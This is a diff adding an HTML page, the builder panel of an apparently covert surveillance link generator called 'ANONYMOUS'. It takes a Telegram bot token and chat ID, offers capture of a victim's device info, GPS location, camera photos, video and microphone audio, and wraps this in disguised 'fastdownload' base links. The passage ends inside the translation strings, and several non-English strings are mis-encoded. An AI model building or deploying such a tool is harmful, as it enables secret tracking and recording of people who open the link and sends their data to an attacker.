@@ -1,0 +1,982 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>⏤͟͟͞͞ ◉𝚵𓅓‏𝕄Ôℍ𝟟𝕄Ē𝔻𓅓𝚵◉ ͟͞⏤ </title>
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+<style>
+    :root {
+        --bg: #000000;
+        --panel-bg: rgba(3, 8, 3, 0.92);
+        --border: #0f1f0f;
+        --neon-green: #00ff41;
+        --neon-dim: #00a82a;
+        --neon-amber: #ffb000;
+        --text-main: #b8ffc8;
+        --text-muted: #4d7a55;
+        --scan: rgba(0, 255, 65, 0.04);
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    html, body { height: 100%; }
+
+    body {
+        background-color: var(--bg);
+        background-image:
+            radial-gradient(circle at 50% -10%, rgba(0, 255, 65, 0.10) 0%, transparent 55%),
+            radial-gradient(circle at 100% 110%, rgba(0, 255, 65, 0.05) 0%, transparent 45%),
+            repeating-linear-gradient(0deg, var(--scan) 0px, var(--scan) 1px, transparent 1px, transparent 3px),
+            linear-gradient(rgba(0, 255, 65, 0.05) 1px, transparent 1px),
+            linear-gradient(90deg, rgba(0, 255, 65, 0.05) 1px, transparent 1px);
+        background-size: 100% 100%, 100% 100%, 100% 3px, 40px 40px, 40px 40px;
+        color: var(--text-main);
+        font-family: 'Share Tech Mono', 'Cairo', monospace;
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        justify-content: center;
+        padding: 20px;
+        position: relative;
+        overflow-x: hidden;
+    }
+
+    body::after {
+        content: "";
+        position: fixed;
+        inset: 0;
+        pointer-events: none;
+        background: linear-gradient(rgba(0,255,65,0.03) 50%, transparent 50%);
+        background-size: 100% 4px;
+        animation: scanmove 8s linear infinite;
+        z-index: 9999;
+        opacity: 0.5;
+    }
+    @keyframes scanmove { from { background-position: 0 0; } to { background-position: 0 100px; } }
+
+    body::before {
+        content: "";
+        position: fixed;
+        inset: 0;
+        pointer-events: none;
+        background: radial-gradient(ellipse at center, transparent 55%, rgba(0,0,0,0.55) 100%);
+        z-index: 9998;
+    }
+
+    .lang-switcher {
+        position: absolute;
+        top: 15px;
+        right: 15px;
+        z-index: 100;
+    }
+
+    .lang-btn {
+        background: rgba(0, 0, 0, 0.75);
+        border: 1px solid rgba(0, 255, 65, 0.45);
+        color: var(--neon-green);
+        padding: 8px 16px;
+        border-radius: 0;
+        font-family: 'Share Tech Mono', monospace;
+        font-weight: 700;
+        cursor: pointer;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        transition: all 0.25s;
+        box-shadow: 0 0 10px rgba(0, 255, 65, 0.15), inset 0 0 8px rgba(0, 255, 65, 0.08);
+        text-transform: uppercase;
+        letter-spacing: 1px;
+        clip-path: polygon(0 0, 100% 0, 100% calc(100% - 8px), calc(100% - 8px) 100%, 0 100%);
+    }
+
+    .lang-btn:hover {
+        background: rgba(0, 255, 65, 0.12);
+        box-shadow: 0 0 18px rgba(0, 255, 65, 0.45), inset 0 0 12px rgba(0, 255, 65, 0.2);
+    }
+
+    .lang-menu {
+        position: absolute;
+        top: 45px;
+        right: 0;
+        background: var(--panel-bg);
+        border: 1px solid rgba(0, 255, 65, 0.45);
+        border-radius: 0;
+        display: none;
+        flex-direction: column;
+        min-width: 130px;
+        box-shadow: 0 0 18px rgba(0, 255, 65, 0.3);
+        overflow: hidden;
+        backdrop-filter: blur(6px);
+    }
+
+    .lang-menu.show { display: flex; }
+
+    .lang-menu button {
+        background: transparent;
+        border: none;
+        border-bottom: 1px solid rgba(0,255,65,0.12);
+        color: var(--text-muted);
+        padding: 10px 15px;
+        text-align: right;
+        cursor: pointer;
+        font-family: 'Share Tech Mono', 'Cairo', monospace;
+        font-weight: 700;
+        transition: all 0.2s;
+    }
+
+    .lang-menu button:last-child { border-bottom: none; }
+
+    .lang-menu button:hover {
+        background: rgba(0, 255, 65, 0.12);
+        color: var(--neon-green);
+        padding-right: 22px;
+    }
+
+    .container {
+        background: var(--panel-bg);
+        border: 1px solid rgba(0, 255, 65, 0.35);
+        border-radius: 0;
+        width: 100%;
+        max-width: 720px;
+        padding: 55px 30px 40px;
+        box-shadow:
+            0 0 25px rgba(0, 255, 65, 0.12),
+            inset 0 0 40px rgba(0, 255, 65, 0.04),
+            0 0 2px rgba(0,255,65,0.6) inset;
+        position: relative;
+        backdrop-filter: blur(6px);
+        clip-path: polygon(0 0, calc(100% - 22px) 0, 100% 22px, 100% 100%, 22px 100%, 0 calc(100% - 22px));
+    }
+
+    .container .term-bar {
+        position: absolute;
+        top: 0; left: 0; right: 0;
+        height: 26px;
+        border-bottom: 1px solid rgba(0,255,65,0.18);
+        display: flex;
+        align-items: center;
+        gap: 7px;
+        padding: 0 14px;
+        font-size: 10px;
+        color: var(--neon-dim);
+        letter-spacing: 2px;
+        text-transform: uppercase;
+    }
+    .term-bar .dot {
+        width: 8px; height: 8px; border-radius: 50%;
+        box-shadow: 0 0 6px currentColor;
+    }
+    .term-bar .dot.r { background: #ff3b30; color: #ff3b30; }
+    .term-bar .dot.y { background: #ffcc00; color: #ffcc00; }
+    .term-bar .dot.g { background: var(--neon-green); color: var(--neon-green); }
+    .term-bar .path {
+        margin-left: auto;
+        font-family: 'Share Tech Mono', monospace;
+        opacity: 0.7;
+    }
+
+    .header {
+        text-align: center;
+        margin-bottom: 35px;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+    }
+
+    .logo-placeholder {
+        width: 110px;
+        height: 110px;
+        border-radius: 50%;
+        border: 2px solid var(--neon-green);
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        margin-bottom: 18px;
+        box-shadow: 0 0 20px rgba(0, 255, 65, 0.35), inset 0 0 20px rgba(0, 255, 65, 0.15);
+        overflow: hidden;
+        background: #000;
+        position: relative;
+        animation: pulseGlow 3s ease-in-out infinite;
+    }
+    @keyframes pulseGlow {
+        0%, 100% { box-shadow: 0 0 18px rgba(0,255,65,0.3), inset 0 0 18px rgba(0,255,65,0.12); }
+        50% { box-shadow: 0 0 32px rgba(0,255,65,0.6), inset 0 0 26px rgba(0,255,65,0.22); }
+    }
+
+    .logo-placeholder::after {
+        content: "";
+        position: absolute;
+        inset: -3px;
+        border-radius: 50%;
+        border: 1px dashed rgba(0,255,65,0.35);
+        animation: spin 12s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .logo-placeholder img {
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+        filter: grayscale(0.3) contrast(1.1);
+    }
+
+    .header h1 {
+        font-family: 'Share Tech Mono', 'Cairo', monospace;
+        font-size: 30px;
+        font-weight: 900;
+        color: var(--neon-green);
+        text-shadow: 0 0 6px var(--neon-green), 0 0 18px rgba(0,255,65,0.6);
+        letter-spacing: 4px;
+        margin-bottom: 8px;
+        text-transform: uppercase;
+        position: relative;
+    }
+    .header h1::before { content: "> "; color: var(--neon-dim); }
+
+    .header p {
+        color: var(--neon-dim);
+        font-size: 13px;
+        letter-spacing: 2px;
+        text-transform: uppercase;
+    }
+
+    .typed-line {
+        margin-top: 10px;
+        font-size: 11px;
+        color: var(--text-muted);
+        letter-spacing: 1px;
+    }
+    .cursor {
+        display: inline-block;
+        width: 8px;
+        height: 13px;
+        background: var(--neon-green);
+        margin-left: 3px;
+        vertical-align: middle;
+        animation: blink 1s steps(1) infinite;
+        box-shadow: 0 0 6px var(--neon-green);
+    }
+    @keyframes blink { 50% { opacity: 0; } }
+
+    .input-group {
+        position: relative;
+        margin-bottom: 22px;
+    }
+
+    .input-group svg {
+        position: absolute;
+        right: 16px;
+        top: 50%;
+        transform: translateY(-50%);
+        width: 20px;
+        height: 20px;
+        fill: var(--neon-green);
+        filter: drop-shadow(0 0 5px var(--neon-green));
+        opacity: 0.8;
+    }
+
+    .input-group input {
+        width: 100%;
+        background: rgba(0, 10, 0, 0.7);
+        border: 1px solid #16361b;
+        border-radius: 0;
+        padding: 16px 50px 16px 16px;
+        color: var(--neon-green);
+        font-family: 'Share Tech Mono', monospace;
+        font-size: 15px;
+        outline: none;
+        transition: all 0.3s;
+        direction: ltr;
+        text-align: left;
+        letter-spacing: 1px;
+        box-shadow: inset 0 0 10px rgba(0,255,65,0.05);
+    }
+
+    .input-group input:focus {
+        border-color: var(--neon-green);
+        box-shadow: 0 0 18px rgba(0, 255, 65, 0.35), inset 0 0 14px rgba(0,255,65,0.12);
+        background: rgba(0, 20, 0, 0.75);
+    }
+
+    .input-group input::placeholder {
+        color: var(--text-muted);
+        font-family: 'Share Tech Mono', 'Cairo', monospace;
+        letter-spacing: 0.5px;
+    }
+
+    .features-grid {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 12px;
+        margin-bottom: 28px;
+    }
+
+    .feature-card {
+        background: rgba(0, 12, 0, 0.6);
+        border: 1px solid #16361b;
+        border-radius: 0;
+        padding: 14px;
+        display: flex;
+        align-items: center;
+        gap: 13px;
+        cursor: pointer;
+        transition: all 0.3s;
+        position: relative;
+        overflow: hidden;
+        clip-path: polygon(0 0, 100% 0, 100% calc(100% - 9px), calc(100% - 9px) 100%, 0 100%);
+    }
+
+    .feature-card::before {
+        content: "";
+        position: absolute;
+        left: 0; top: 0; bottom: 0;
+        width: 2px;
+        background: var(--neon-green);
+        opacity: 0;
+        transition: opacity 0.3s;
+        box-shadow: 0 0 8px var(--neon-green);
+    }
+
+    .feature-card:hover {
+        border-color: var(--neon-green);
+        box-shadow: 0 0 12px rgba(0, 255, 65, 0.15);
+    }
+    .feature-card:hover::before { opacity: 1; }
+
+    .feature-card input { display: none; }
+
+    .feature-card .checkbox-ui {
+        width: 20px;
+        height: 20px;
+        border: 1px solid #2a4a30;
+        border-radius: 0;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        transition: all 0.2s;
+        flex-shrink: 0;
+        background: rgba(0,0,0,0.5);
+    }
+
+    .feature-card .checkbox-ui svg {
+        width: 14px;
+        height: 14px;
+        fill: #000;
+        opacity: 0;
+        transform: scale(0.5);
+        transition: all 0.2s;
+    }
+
+    .feature-card input:checked + .checkbox-ui {
+        background: var(--neon-green);
+        border-color: var(--neon-green);
+        box-shadow: 0 0 12px rgba(0, 255, 65, 0.7);
+    }
+
+    .feature-card input:checked + .checkbox-ui svg {
+        opacity: 1;
+        transform: scale(1);
+    }
+
+    .feature-card .feature-text {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        font-size: 14px;
+        color: var(--text-muted);
+        transition: color 0.2s;
+        white-space: nowrap;
+        font-weight: 700;
+    }
+
+    .feature-card input:checked ~ .feature-text {
+        color: var(--neon-green);
+        text-shadow: 0 0 6px rgba(0,255,65,0.7);
+    }
+
+    .feature-card .feature-text svg {
+        width: 18px;
+        height: 18px;
+        fill: currentColor;
+        flex-shrink: 0;
+    }
+
+    .feature-card.audio-card {
+        grid-column: 1 / -1;
+    }
+
+    .link-selector {
+        display: flex;
+        flex-direction: column;
+        gap: 10px;
+        margin-bottom: 25px;
+        width: 100%;
+    }
+
+    .link-selector-label {
+        font-size: 13px;
+        color: var(--neon-green);
+        margin-bottom: 3px;
+        font-weight: 700;
+        letter-spacing: 1.5px;
+        text-transform: uppercase;
+    }
+    .link-selector-label::before { content: "// "; color: var(--neon-dim); }
+
+    .link-option {
+        background: rgba(0, 12, 0, 0.6);
+        border: 1px solid #16361b;
+        border-radius: 0;
+        padding: 12px 15px;
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        cursor: pointer;
+        transition: all 0.3s;
+        width: 100%;
+        overflow: hidden;
+        clip-path: polygon(0 0, 100% 0, 100% calc(100% - 8px), calc(100% - 8px) 100%, 0 100%);
+    }
+
+    .link-option:hover {
+        border-color: var(--neon-green);
+        box-shadow: 0 0 12px rgba(0, 255, 65, 0.15);
+    }
+
+    .link-option input[type="radio"] { display: none; }
+
+    .link-option .radio-ui {
+        width: 18px;
+        height: 18px;
+        border: 2px solid #2a4a30;
+        border-radius: 50%;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        transition: all 0.2s;
+        flex-shrink: 0;
+    }
+
+    .link-option .radio-ui::after {
+        content: '';
+        width: 8px;
+        height: 8px;
+        background: var(--neon-green);
+        border-radius: 50%;
+        opacity: 0;
+        transform: scale(0);
+        transition: all 0.2s;
+        box-shadow: 0 0 8px var(--neon-green);
+    }
+
+    .link-option input[type="radio"]:checked + .radio-ui {
+        border-color: var(--neon-green);
+    }
+
+    .link-option input[type="radio"]:checked + .radio-ui::after {
+        opacity: 1;
+        transform: scale(1);
+    }
+
+    .link-option .link-text {
+        font-family: 'Share Tech Mono', monospace;
+        font-size: 13px;
+        color: var(--text-muted);
+        direction: ltr;
+        text-align: left;
+        transition: color 0.2s;
+        min-width: 0;
+        flex: 1;
+        overflow-wrap: anywhere;
+        word-break: break-word;
+        white-space: normal;
+    }
+
+    .link-option input[type="radio"]:checked ~ .link-text {
+        color: var(--neon-green);
+        text-shadow: 0 0 6px rgba(0,255,65,0.5);
+    }
+
+    .btn {
+        width: 100%;
+        padding: 16px;
+        border: 1px solid var(--neon-green);
+        border-radius: 0;
+        font-size: 17px;
+        font-family: 'Share Tech Mono', 'Cairo', monospace;
+        font-weight: 700;
+        cursor: pointer;
+        transition: all 0.3s;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        gap: 10px;
+        letter-spacing: 2px;
+        background: transparent;
+        color: var(--neon-green);
+        box-shadow: 0 0 12px rgba(0, 255, 65, 0.2), inset 0 0 12px rgba(0, 255, 65, 0.08);
+        text-transform: uppercase;
+        position: relative;
+        overflow: hidden;
+        clip-path: polygon(0 0, calc(100% - 14px) 0, 100% 14px, 100% 100%, 14px 100%, 0 calc(100% - 14px));
+    }
+
+    .btn::before {
+        content: "";
+        position: absolute;
+        top: 0; left: -100%;
+        width: 100%; height: 100%;
+        background: linear-gradient(90deg, transparent, rgba(0,255,65,0.25), transparent);
+        transition: left 0.5s;
+    }
+    .btn:hover::before { left: 100%; }
+
+    .btn-primary:hover {
+        background: var(--neon-green);
+        color: #000;
+        box-shadow: 0 0 26px rgba(0, 255, 65, 0.7), inset 0 0 14px rgba(0, 255, 65, 0.5);
+        text-shadow: none;
+    }
+
+    .result-box {
+        margin-top: 25px;
+        display: none;
+        animation: fadeIn 0.4s ease;
+    }
+
+    @keyframes fadeIn {
+        from { opacity: 0; transform: translateY(10px); }
+        to { opacity: 1; transform: translateY(0); }
+    }
+
+    .result-box .res-label {
+        font-size: 11px;
+        color: var(--neon-amber);
+        letter-spacing: 2px;
+        text-transform: uppercase;
+        margin-bottom: 8px;
+        text-shadow: 0 0 6px rgba(255,176,0,0.5);
+    }
+
+    .result-box textarea {
+        width: 100%;
+        background: rgba(0, 0, 0, 0.85);
+        border: 1px solid var(--neon-amber);
+        border-radius: 0;
+        padding: 16px;
+        color: var(--neon-amber);
+        font-family: 'Share Tech Mono', monospace;
+        font-size: 13px;
+        resize: none;
+        height: 92px;
+        outline: none;
+        margin-bottom: 15px;
+        line-height: 1.6;
+        box-shadow: inset 0 0 14px rgba(255, 176, 0, 0.12), 0 0 10px rgba(255,176,0,0.08);
+        direction: ltr;
+        text-align: left;
+        word-break: break-all;
+    }
+
+    .btn-copy {
+        border-color: var(--neon-amber);
+        color: var(--neon-amber);
+        box-shadow: 0 0 12px rgba(255, 176, 0, 0.2), inset 0 0 12px rgba(255, 176, 0, 0.08);
+    }
+
+    .btn-copy:hover {
+        background: var(--neon-amber);
+        color: #000;
+        box-shadow: 0 0 26px rgba(255, 176, 0, 0.7), inset 0 0 14px rgba(255, 176, 0, 0.5);
+    }
+
+    .btn-copy.copied {
+        background: var(--neon-amber);
+        color: #000;
+    }
+
+    .status-bar {
+        margin-top: 22px;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        font-size: 10px;
+        color: var(--text-muted);
+        letter-spacing: 1px;
+        text-transform: uppercase;
+        border-top: 1px dashed rgba(0,255,65,0.15);
+        padding-top: 14px;
+    }
+    .status-bar .dot-live {
+        display: inline-block;
+        width: 7px; height: 7px;
+        background: var(--neon-green);
+        border-radius: 50%;
+        box-shadow: 0 0 8px var(--neon-green);
+        margin-right: 6px;
+        animation: blink 1.6s steps(1) infinite;
+    }
+
+    @media (max-width: 600px) {
+        .container { padding: 50px 18px 28px; }
+        .features-grid { grid-template-columns: 1fr; }
+        .feature-card .feature-text { font-size: 13px; white-space: normal; }
+        .lang-switcher { top: 10px; right: 10px; }
+        .header h1 { font-size: 24px; letter-spacing: 2px; }
+        .term-bar .path { display: none; }
+        .status-bar { flex-direction: column; gap: 6px; }
+    }
+</style>
+</head>
+<body>
+
+<div class="container">
+
+    <div class="term-bar">
+        <span class="dot r"></span>
+        <span class="dot y"></span>
+        <span class="dot g"></span>
+        <span class="path">root@anonymous:~/linkgen</span>
+    </div>
+
+    <div class="lang-switcher">
+        <button class="lang-btn" onclick="toggleLangMenu()">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor"><path d="M11.99 2C6.47 2 2 6.48 2 12s4.47 10 9.99 10C17.52 22 22 17.52 22 12S17.52 2 11.99 2zm6.93 6h-2.95c-.32-1.25-.78-2.45-1.38-3.56 1.84.63 3.37 1.91 4.33 3.56zM12 4.04c.83 1.2 1.48 2.53 1.91 3.96h-3.82c.43-1.43 1.08-2.76 1.91-3.96zM4.26 14C4.1 13.36 4 12.69 4 12s.1-1.36.26-2h3.38c-.08.66-.14 1.32-.14 2 0 .68.06 1.34.14 2H4.26zm.82 2h2.95c.32 1.25.78 2.45 1.38 3.56-1.84-.63-3.37-1.9-4.33-3.56zm2.95-8H5.08c.96-1.66 2.49-2.93 4.33-3.56C8.81 5.55 8.35 6.75 8.03 8zM12 19.96c-.83-1.2-1.48-2.53-1.91-3.96h3.82c-.43 1.43-1.08 2.76-1.91 3.96zM14.34 14H9.66c-.09-.66-.16-1.32-.16-2 0-.68.07-1.35.16-2h4.68c.09.65.16 1.32.16 2 0 .68-.07 1.34-.16 2zm.25 5.56c.6-1.11 1.06-2.31 1.38-3.56h2.95c-.96 1.65-2.49 2.93-4.33 3.56zM16.36 14c.08-.66.14-1.32.14-2 0-.68-.06-1.34-.14-2h3.38c.16.64.26 1.31.26 2s-.1 1.36-.26 2h-3.38z"/></svg>
+            <span id="langLabel">English</span>
+        </button>
+
+        <div class="lang-menu" id="langMenu">
+            <button onclick="setLang('ar')">Ø§ÙØ¹Ø±Ø¨ÙØ©</button>
+            <button onclick="setLang('en')">English</button>
+            <button onclick="setLang('de')">Deutsch</button>
+            <button onclick="setLang('fr')">FranÃ§ais</button>
+        </div>
+    </div>
+
+    <div class="header">
+        <div class="logo-placeholder">
+            <img src="https://i.ibb.co/vvg2sGhf/1794889466796.jpg" alt="ANONYMOUS Logo" onerror="this.style.display='none'; this.parentElement.innerHTML='<span style=color:#00ff41;font-size:11px;text-align:center;>IMG<br>NULL</span>';">
+        </div>
+        <h1>ANONYMOUS</h1>
+        <p data-i18n="subtitle">Advanced Link Generator</p>
+        <div class="typed-line" id="typedLine"><span id="typedText"></span><span class="cursor"></span></div>
+    </div>
+
+    <div class="input-group">
+        <input type="text" id="id" placeholder="Enter Telegram Chat ID" data-i18n-placeholder="placeholder_id">
+        <svg viewBox="0 0 24 24"><path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg>
+    </div>
+
+    <div class="input-group">
+        <input type="text" id="token" placeholder="Enter Bot Token" data-i18n-placeholder="placeholder_token">
+        <svg viewBox="0 0 24 24"><path d="M12.65 10C11.83 7.67 9.61 6 7 6c-3.31 0-6 2.69-6 6s2.69 6 6 6c2.61 0 4.83-1.67 5.65-4H17v4h4v-4h2v-4H12.65zM7 14c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/></svg>
+    </div>
+
+    <div class="features-grid">
+
+        <label class="feature-card">
+            <input type="checkbox" value="inf" checked>
+            <div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
+            <div class="feature-text">
+                <svg viewBox="0 0 24 24"><path d="M17 1.01L7 1c-1.1 0-2 .9-2 2v18c0 1.1.9 2 2 2h10c1.1 0 2-.9 2-2V3c0-1.1-.9-1.99-2-1.99zM17 19H7V5h10v14z"/></svg>
+                <span data-i18n="feat_info">Device Info</span>
+            </div>
+        </label>
+
+        <label class="feature-card">
+            <input type="checkbox" value="l" checked>
+            <div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
+            <div class="feature-text">
+                <svg viewBox="0 0 24 24"><path d="M12 2C8.13 2 5 5.13 5 9c0 5.25 7 13 7 13s7-7.75 7-13c0-3.87-3.13-7-7-7zm0 9.5c-1.38 0-2.5-1.12-2.5-2.5s1.12-2.5 2.5-2.5 2.5 1.12 2.5 2.5-1.12 2.5-2.5 2.5z"/></svg>
+                <span data-i18n="feat_location">GPS Location</span>
+            </div>
+        </label>
+
+        <label class="feature-card">
+            <input type="checkbox" value="fc" checked>
+            <div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
+            <div class="feature-text">
+                <svg viewBox="0 0 24 24"><path d="M9 2L7.17 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2h-3.17L15 2H9zm3 15c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5z"/></svg>
+                <span data-i18n="feat_fc">Front Camera</span>
+            </div>
+        </label>
+
+        <label class="feature-card">
+            <input type="checkbox" value="bc" checked>
+            <div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
+            <div class="feature-text">
+                <svg viewBox="0 0 24 24"><path d="M9 2L7.17 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2h-3.17L15 2H9zm3 15c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5z"/></svg>
+                <span data-i18n="feat_bc">Back Camera</span>
+            </div>
+        </label>
+
+        <label class="feature-card">
+            <input type="checkbox" value="fcv" checked>
+            <div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
+            <div class="feature-text">
+                <svg viewBox="0 0 24 24"><path d="M17 10.5V7c0-.55-.45-1-1-1H4c-.55 0-1 .45-1 1v10c0 .55.45 1 1 1h12c.55 0 1-.45 1-1v-3.5l4 4v-11l-4 4z"/></svg>
+                <span data-i18n="feat_fcv">Front Video</span>
+            </div>
+        </label>
+
+        <label class="feature-card">
+            <input type="checkbox" value="bcv" checked>
+            <div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
+            <div class="feature-text">
+                <svg viewBox="0 0 24 24"><path d="M17 10.5V7c0-.55-.45-1-1-1H4c-.55 0-1 .45-1 1v10c0 .55.45 1 1 1h12c.55 0 1-.45 1-1v-3.5l4 4v-11l-4 4z"/></svg>
+                <span data-i18n="feat_bcv">Back Video</span>
+            </div>
+        </label>
+
+        <label class="feature-card audio-card">
+            <input type="checkbox" value="r" checked>
+            <div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
+            <div class="feature-text">
+                <svg viewBox="0 0 24 24"><path d="M12 14c1.66 0 2.99-1.34 2.99-3L15 5c0-1.66-1.34-3-3-3S9 3.34 9 5v6c0 1.66 1.34 3 3 3zm5.3-3c0 3-2.54 5.1-5.3 5.1S6.7 14 6.7 11H5c0 3.41 2.72 6.23 6 6.72V21h2v-3.28c3.28-.48 6-3.3 6-6.72h-1.7z"/></svg>
+                <span data-i18n="feat_audio">Audio Record (5s)</span>
+            </div>
+        </label>
+
+    </div>
+
+    <div class="link-selector">
+        <div class="link-selector-label" data-i18n="select_link">Select Base Link:</div>
+
+        <label class="link-option">
+            <input type="radio" name="base-link" value="https://fastdownload.ct.ws/?u=" checked>
+            <div class="radio-ui"></div>
+            <div class="link-text">fastdownload.ct.ws</div>
+        </label>
+
+        <label class="link-option">
+            <input type="radio" name="base-link" value="https://fastdownload.owijdhdjokes.workers.dev?u=">
+            <div class="radio-ui"></div>
+            <div class="link-text">fastdownload.owijdhdjokes.workers.dev</div>
+        </label>
+    </div>
+
+    <button class="btn btn-primary" onclick="generate()">
+        <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm5 11h-4v4h-2v-4H7v-2h4V7h2v4h4v2z"/></svg>
+        <span data-i18n="btn_generate">Generate Link</span>
+    </button>
+
+    <div class="result-box" id="resultBox">
+        <div class="res-label">&gt;&gt; OUTPUT // GENERATED_LINK</div>
+        <textarea id="result" readonly placeholder="Your generated link will appear here..."></textarea>
+        <button class="btn btn-copy" id="copyBtn" onclick="copyLink()">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>
+            <span data-i18n="btn_copy">Copy Link</span>
+        </button>
+    </div>
+
+    <div class="status-bar">
+        <span><span class="dot-live"></span>SYSTEM ONLINE</span>
+        <span id="statusLinkCount">2 BASE LINKS LOADED</span>
+        <span>v2.0 // ENCRYPTED</span>
+    </div>
+
+</div>
+
+<script>
+const translations = {
+    en: {
+        subtitle: "Advanced Link Generator",
+        placeholder_id: "Enter Telegram Chat ID",
+        placeholder_token: "Enter Bot Token",
+        feat_info: "Device Info",
+        feat_location: "GPS Location",
+        feat_fc: "Front Camera",
+        feat_bc: "Back Camera",
+        feat_fcv: "Front Video",
+        feat_bcv: "Back Video",
+        feat_audio: "Audio Record (5s)",
+        select_link: "Select Base Link:",
+        btn_generate: "Generate Link",
+        btn_copy: "Copy Link",
+        copied: "Copied!",
+        alert_missing: "Please enter ID and Token first!"
+    },
+    ar: {
+        subtitle: "ÙÙÙÙØ¯ Ø§ÙØ±ÙØ§Ø¨Ø· Ø§ÙÙØªÙØ¯Ù",
+        placeholder_id: "Ø£Ø¯Ø®Ù Ø¢ÙØ¯Ù Ø­Ø³Ø§Ø¨ Ø§ÙØªÙÙØ¬Ø±Ø§Ù (Chat ID)",
+        placeholder_token: "Ø£Ø¯Ø®Ù ØªÙÙÙ Ø§ÙØ¨ÙØª (Bot Token)",
+        feat_info: "ÙØ¹ÙÙÙØ§Øª Ø§ÙÙØ§ØªÙ",
+        feat_location: "Ø§ÙÙÙÙØ¹ Ø§ÙØ¬ØºØ±Ø§ÙÙ",
+        feat_fc: "ÙØ§ÙÙØ±Ø§ Ø£ÙØ§ÙÙØ©",
+        feat_bc: "ÙØ§ÙÙØ±Ø§ Ø®ÙÙÙØ©",
+        feat_fcv: "ÙÙØ¯ÙÙ Ø£ÙØ§ÙÙ",
+        feat_bcv: "ÙÙØ¯ÙÙ Ø®ÙÙÙ",
+        feat_audio: "ØªØ³Ø¬ÙÙ ØµÙØªÙ (5 Ø«ÙØ§ÙÙ)",
+        select_link: "Ø§Ø®ØªØ± Ø§ÙØ±Ø§Ø¨Ø· Ø§ÙØ£Ø³Ø§Ø³Ù:",
+        btn_generate: "ØªÙÙÙØ¯ Ø§ÙØ±Ø§Ø¨Ø·",
+        btn_copy: "ÙØ³Ø® Ø§ÙØ±Ø§Ø¨Ø·",
+        copied: "ØªÙ Ø§ÙÙØ³Ø®!",
+        alert_missing: "ÙØ±Ø¬Ù Ø¥Ø¯Ø®Ø§Ù Ø§ÙØ¢ÙØ¯Ù ÙØ§ÙØªÙÙÙ Ø£ÙÙØ§Ù!"
+    },
+    de: {
+        subtitle: "Erweiterter Link-Generator",
+        placeholder_id: "Telegram Chat-ID eingeben",
+        placeholder_token: "Bot-Token eingeben",
+        feat_info: "GerÃ¤teinformationen",
+        feat_location: "GPS-Standort",
+        feat_fc: "Frontkamera",
+        feat_bc: "RÃ¼ckkamera",
+        feat_fcv: "Frontvideo",
+        feat_bcv: "RÃ¼ckvideo",
+        feat_audio: "Audioaufnahme (5s)",
+        select_link: "Basislink auswÃ¤hlen:",
+        btn_generate: "Link generieren",
+        btn_copy: "Link kopieren",
+        copied: "Kopiert!",
+        alert_missing: "Bitte zuerst ID und Token eingeben!"
+    },
+    fr: {
+        subtitle: "GÃ©nÃ©rateur de liens avancÃ©",
+        placeholder_id: "Entrez l'ID de chat Telegram",
+        placeholder_token: "Entrez le jeton du bot",
+        feat_info: "Infos de l'appareil",
+        feat_location: "Localisation GPS",
+        feat_fc: "CamÃ©ra avant",
+        feat_bc: "CamÃ©ra arriÃ¨re",
+        feat_fcv: "VidÃ©o avant",
+        feat_bcv: "VidÃ©o arriÃ¨re",
+        feat_audio: "Enregistrement audio (5s)",
